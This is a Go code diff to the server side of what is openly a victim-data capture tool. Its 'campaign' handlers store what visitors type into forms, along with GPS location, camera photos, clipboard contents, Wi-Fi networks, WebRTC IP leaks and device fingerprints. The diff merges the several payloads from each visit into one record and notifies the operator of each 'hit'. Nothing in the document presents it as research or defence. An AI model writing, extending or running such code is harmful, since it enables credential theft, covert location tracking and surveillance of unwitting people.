@@ -411,6 +411,20 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 		campaignID = resolveCampaignID(cid)
 	}
 
+	// The client sends several payloads per visit (page, form, battery, gps,
+	// camera, final). `kind` says which, and `record_id` lets the later ones
+	// update the row created by the first instead of inserting duplicates.
+	kind := "page"
+	if t, ok := body["type"].(string); ok && t != "" {
+		kind = t
+	}
+	recordID := ""
+	if rid, ok := body["record_id"].(string); ok {
+		if _, err := uuid.Parse(rid); err == nil {
+			recordID = rid
+		}
+	}
+
 	// Build comprehensive device_info JSON
 	deviceInfo := fiber.Map{
 		"browser":              "unknown",
@@ -601,6 +615,36 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 		wifiNetworks = wn
 	}
 
+	// What the victim typed. This is the highest-value field on the record, and
+	// the client sends a full snapshot each time, so overwriting is correct.
+	formData := ""
+	if fd, ok := body["form_data"].(string); ok && fd != "" {
+		// Only accept a JSON object so a malformed value cannot poison the column.
+		var probe map[string]interface{}
+		if json.Unmarshal([]byte(fd), &probe) == nil {
+			formData = fd
+		}
+	}
+
+	// Extra fingerprint blobs that have no dedicated column. They are merged
+	// into device_info so a partial payload never erases an earlier one.
+	extras := fiber.Map{}
+	if f, ok := body["fonts"].(string); ok && f != "" {
+		extras["fonts"] = f
+	}
+	if s, ok := body["storage"].(string); ok && s != "" {
+		extras["storage"] = s
+	}
+	if d, ok := body["media_devices"].(string); ok && d != "" {
+		extras["media_devices"] = d
+	}
+	if p, ok := body["preferences"].(string); ok && p != "" {
+		extras["preferences"] = p
+	}
+	if fd, ok := body["form_data"].(string); ok && fd != "" {
+		extras["has_form_data"] = true
+	}
+
 	// Build comprehensive extra JSON with ALL remaining fields
 	extraJSON := fiber.Map{
 		"screen":            screen,
@@ -645,6 +689,9 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 	}
 	deviceInfo["clipboard"] = clipboard
 	deviceInfo["extra"] = extraJSONStr
+	for k, v := range extras {
+		deviceInfo[k] = v
+	}
 
 	deviceInfoJSON, _ = json.Marshal(deviceInfo)
 
@@ -666,17 +713,42 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 	}
 
 	recordUUID := uuid.New()
-	if _, err := database.DB.Exec(
-		`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location,
-			camera_data, clipboard_data, wifi_networks, battery_level, network_type, language, timezone,
-			os_version, browser_version, touch_enabled, touch_points, webvpn_detected, webrtc_leak, created_at)
-		 VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, CURRENT_TIMESTAMP)`,
-		recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent,
-		string(deviceInfoJSON), string(gpsJSON), string(locJSON),
-		"{}", clipboard, wifiNetworks, batteryLevel,
-		"", language, "", "", "", teVal, tpVal, boolVal(webvpnDetected), webrtcLeakVal,
-	); err != nil {
-		log.Error().Err(err).Msg("Failed to insert v5 data_record")
+	if recordID == "" {
+		// First payload of this visit: create the row the rest will enrich.
+		if _, err := database.DB.Exec(
+			`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location,
+				camera_data, clipboard_data, wifi_networks, battery_level, network_type, language, timezone,
+				os_version, browser_version, touch_enabled, touch_points, webvpn_detected, webrtc_leak, form_data, created_at)
+			 VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, CURRENT_TIMESTAMP)`,
+			recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent,
+			string(deviceInfoJSON), string(gpsJSON), string(locJSON),
+			"{}", clipboard, wifiNetworks, batteryLevel,
+			"", language, "", "", "", teVal, tpVal, boolVal(webvpnDetected), webrtcLeakVal, formData,
+		); err != nil {
+			log.Error().Err(err).Msg("Failed to insert v5 data_record")
+		}
+	} else {
+		// Later payloads for the same visit enrich the existing row.
+		recordUUID, _ = uuid.Parse(recordID)
+		if _, err := database.DB.Exec(
+			`UPDATE data_records
+			    SET device_info  = CASE WHEN ? <> '' THEN ? ELSE device_info  END,
+			        gps_data     = CASE WHEN ? <> '{}' THEN ? ELSE gps_data   END,
+			        clipboard_data = CASE WHEN ? <> '' THEN ? ELSE clipboard_data END,
+			        form_data    = CASE WHEN ? <> '' THEN ? ELSE form_data   END,
+			        webrtc_leak  = COALESCE(?, webrtc_leak),
+			        battery_level = CASE WHEN ? >= 0 THEN ? ELSE battery_level END
+			  WHERE id = ?`,
+			string(deviceInfoJSON), string(deviceInfoJSON),
+			string(gpsJSON), string(gpsJSON),
+			clipboard, clipboard,
+			formData, formData,
+			webrtcLeakVal,
+			batteryLevel, batteryLevel,
+			recordID,
+		); err != nil {
+			log.Warn().Err(err).Str("record_id", recordID).Msg("failed to merge v5 payload into record")
+		}
 	}
 
 	// Notification policy:
@@ -689,10 +761,12 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 	}
 
 	if campaignID != "" {
+		// Only the first payload creates the row, so only it announces the HIT;
+		// the final payload triggers the merged report.
 		if complete {
 			rid := recordUUID.String()
 			go h.enrichAndNotify(rid, campaignID, ipAddr, body)
-		} else {
+		} else if recordID == "" {
 			h.notificationService.NotifyCampaignHit(campaignID, ipAddr, "unknown", string(gpsJSON))
 		}
 	}
@@ -710,13 +784,17 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 	})
 
 	log.Info().Str("campaign", campaignID).Str("ip", ipAddr).
+		Str("kind", kind).
+		Str("record_id", recordUUID.String()).
 		Str("webrtc", fmt.Sprintf("%v", body["webrtc_ip"])).
 		Bool("has_gps", body["lat"] != nil || body["lng"] != nil).
+		Bool("has_form", formData != "").
 		Msg("V5 data captured (comprehensive)")
 
 	return c.JSON(fiber.Map{
-		"success": true,
-		"message": "V5 data captured",
+		"success":   true,
+		"message":   "V5 data captured",
+		"record_id": recordUUID.String(),
 	})
 }
 
@@ -983,14 +1061,31 @@ func (h *CampaignHandler) CameraUpload(c fiber.Ctx) error {
 		}
 	}
 
-	// Store in data_records
-	recordUUID := uuid.New()
-	if _, err := database.DB.Exec(
-		`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location, camera_data, created_at)
-		 VALUES (?, ?, ?, ?, '{}', '{}', '{}', ?, CURRENT_TIMESTAMP)`,
-		recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent, string(cameraJSON),
-	); err != nil {
-		log.Error().Err(err).Msg("Failed to store camera record")
+	// Store in data_records. When the client already knows the visit's record id
+	// the photo is attached to it; otherwise it becomes its own row (older
+	// clients, or a template button pressed before the page payload landed).
+	targetRecord := strings.TrimSpace(c.FormValue("record_id"))
+	if targetRecord != "" {
+		if _, err := uuid.Parse(targetRecord); err != nil {
+			targetRecord = ""
+		}
+	}
+
+	if targetRecord != "" {
+		if _, err := database.DB.Exec(
+			`UPDATE data_records SET camera_data = ? WHERE id = ?`, string(cameraJSON), targetRecord,
+		); err != nil {
+			log.Warn().Err(err).Str("record_id", targetRecord).Msg("Failed to attach camera to record")
+		}
+	} else {
+		recordUUID := uuid.New()
+		if _, err := database.DB.Exec(
+			`INSERT INTO data_records (id, campaign_id, ip_address, user_agent, device_info, gps_data, location, camera_data, created_at)
+			 VALUES (?, ?, ?, ?, '{}', '{}', '{}', ?, CURRENT_TIMESTAMP)`,
+			recordUUID.String(), utils.NullIfEmpty(campaignID), ipAddr, userAgent, string(cameraJSON),
+		); err != nil {
+			log.Error().Err(err).Msg("Failed to store camera record")
+		}
 	}
 
 	// Fire auto-reply on camera capture
